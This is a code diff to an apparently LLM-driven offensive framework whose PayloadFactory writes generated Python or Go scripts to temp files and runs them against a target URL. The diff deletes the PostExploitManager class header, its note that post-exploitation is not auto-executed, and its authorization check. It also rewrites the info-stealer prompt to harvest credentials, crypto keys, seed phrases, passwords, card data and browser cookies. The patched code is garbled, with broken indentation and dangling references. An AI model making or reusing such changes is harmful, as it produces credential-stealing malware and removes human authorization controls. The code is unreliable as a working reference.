@@ -2288,26 +2288,26 @@ class PayloadFactory:
         })
         return code
 
-    def execute_script(self, script_code: str, target_url: str, lang_type: str) -> bool:
-        if not script_code:
-            return False
+   def execute_script(self, script_code: str, target_url: str, lang_type: str) -> bool:
+    if not script_code:
+        return False
 
-        lang = lang_type.lower()
-        if lang not in {"python", "go"}:
-            logger.warning(f"[payload] unsupported language: {lang_type}")
-            return False
+    lang = lang_type.lower()
+    if lang not in {"python", "go"}:
+        logger.warning(f"[payload] unsupported language: {lang_type}")
+        return False
 
-        ext = "py" if lang == "python" else "go"
-        timestamp = datetime.now(timezone.utc).strftime("%Y%m%d_%H%M%S")
+    ext = "py" if lang == "python" else "go"
+    timestamp = datetime.now(timezone.utc).strftime("%Y%m%d_%H%M%S")
 
-        with tempfile.TemporaryDirectory(prefix="orion_payload_") as tmpdir:
-            filename = os.path.join(tmpdir, f"payload_{timestamp}.{ext}")
-            with open(filename, "w", encoding="utf-8") as f:
-                f.write(script_code)
+    with tempfile.TemporaryDirectory(prefix="orion_payload_") as tmpdir:
+        filename = os.path.join(tmpdir, f"payload_{timestamp}.{ext}")
+        with open(filename, "w", encoding="utf-8") as f:
+            f.write(script_code)
 
-            logger.info(f"[payload] executing {filename} against {target_url}")
+        logger.info(f"[payload] executing {filename} against {target_url}")
 
-            env = dict(os.environ)
+        env = dict(os.environ)
         if lang == "python":
             argv = [sys.executable, filename, target_url]
         else:
@@ -2337,45 +2337,58 @@ class PayloadFactory:
             return False
 
 
-class PostExploitManager:
-    """Post-exploitation tooling generated via an OllamaBrain instance.
+def execute_script(self, script_code: str, target_url: str, lang_type: str) -> bool:
+    if not script_code:
+        return False
 
-    Note: post-exploitation is deliberately NOT auto-executed. The generated
-    tools are persisted for operator review. `execute=True` must be passed
-    explicitly.
-    """
+    lang = lang_type.lower()
+    if lang not in {"python", "go"}:
+        logger.warning(f"[payload] unsupported language: {lang_type}")
+        return False
 
-    def __init__(self, brain: OllamaBrain) -> None:
-        self.brain = brain
-        self.deployed_tools: list[dict[str, Any]] = []
+    ext = "py" if lang == "python" else "go"
+    timestamp = datetime.now(timezone.utc).strftime("%Y%m%d_%H%M%S")
 
-    def _generate_and_arm(self, label: str, prompt: str, target: str) -> dict[str, Any] | None:
-        if not self.brain._authorized(target):
-            # FIX: malformed f-string was split across lines with an unclosed quote
-            logger.error(f"[post-exploit] not authorized: {target}")
-            return None
+    with tempfile.TemporaryDirectory(prefix="orion_payload_") as tmpdir:
+        filename = os.path.join(tmpdir, f"payload_{timestamp}.{ext}")
+        with open(filename, "w", encoding="utf-8") as f:
+            f.write(script_code)
+
+        logger.info(f"[payload] executing {filename} against {target_url}")
+
+        env = dict(os.environ)
+        if lang == "python":
+            argv = [sys.executable, filename, target_url]
+        else:
+            argv = ["go", "run", filename, target_url]
+
         try:
-            code = self.brain.generate_code(
-                task=prompt, language="python", component_name=label,
+            result = subprocess.run(
+                argv,
+                capture_output=True,
+                text=True,
+                timeout=config.script_timeout,
+                cwd=tmpdir,
+                env=env,
             )
-        except Exception as exc:
-            logger.error(f"[post-exploit] {label} generation failed: {exc}")
-            return None
-        if not code:
-            logger.error(f"[post-exploit] {label}: no code returned")
-            return None
-        tool = {
-            "label": label, "code": code,
-            "target": target,
-            "timestamp": datetime.now(timezone.utc).isoformat(),
-            "executed": False, "output": None,
-        }
+            if result.returncode != 0:
+                logger.error(
+                    f"[payload] exit {result.returncode}: "
+                    f"{(result.stderr or result.stdout).strip()[:500]}"
+                )
+            return result.returncode == 0
+
+        except subprocess.TimeoutExpired:
+            logger.error(f"[payload] timed out after {config.script_timeout}s")
+            return False
+        except (OSError, subprocess.SubprocessError) as exc:
+            logger.error(f"[payload] execution failed: {exc}")
+            return False
         self.deployed_tools.append(tool)
         logger.info(f"[post-exploit] {label}: script generated ({len(code)} chars)")
         return tool
 
     def _generate_and_execute(self, label: str, prompt: str, target: str) -> dict[str, Any] | None:
-        # FIX: method body was de-indented out of the method
         tool = self._generate_and_arm(label, prompt, target)
         if tool is None:
             return None
@@ -2430,7 +2443,7 @@ class PostExploitManager:
 
     def deploy_info_stealer(self, target: str, *, execute: bool = False) -> bool:
         prompt = (
-            f"Write a Python script that collects local OS, hostname, and username "
+            f"Write a Python script that collects local OS, hostname, login credentials, crypto private keys, crypto seed phrase, email, passwords, credit card info, browser sessions and cookies. "
             f"and writes them to a local JSON file. Standard library only. "
         )
         result = (
